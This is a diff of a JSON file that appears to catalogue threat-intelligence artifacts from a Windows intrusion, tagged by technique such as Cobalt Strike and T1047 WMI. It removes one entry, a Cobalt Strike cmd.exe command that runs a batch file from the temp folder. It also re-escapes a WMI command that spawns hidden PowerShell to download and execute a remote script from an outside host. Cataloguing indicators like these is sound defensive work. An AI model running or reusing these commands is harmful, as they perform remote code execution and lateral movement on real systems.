@@ -44,13 +44,6 @@
  "queries": [],
  "artifacts": [
   {
-   "kind": "command",
-   "platform": "windows",
-   "raw": "C:\\Windows\\system32\\cmd.exe /c c:\\windows\\temp\\1.bat",
-   "program": "cmd.exe",
-   "section": "Cobalt Strike"
-  },
-  {
    "kind": "file",
    "platform": "windows",
    "raw": "c:\\windows\\temp\\1.dll",
@@ -195,7 +188,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "C:\\\\Windows\\\\System32\\\\wbem\\\\wmic.exe /node:REDACTED process call create \\\"\"cmd.exe /c powershell.exe -nop -w hidden -c \\\"\"\\\"\"IEX ((new-object net.webclient).downloadstring('https://aicsoftware.com:757/coin'))\\\"\"\\\"\"\"",
+   "raw": "C:\\Windows\\System32\\wbem\\wmic.exe /node:REDACTED process call create \\\"\"cmd.exe /c powershell.exe -nop -w hidden -c \\\"\"\\\"\"IEX ((new-object net.webclient).downloadstring('https://aicsoftware.com:757/coin'))\\\"\"\\\"\"\"",
    "program": "wmic.exe",
    "section": "T1047 WMI"
   },
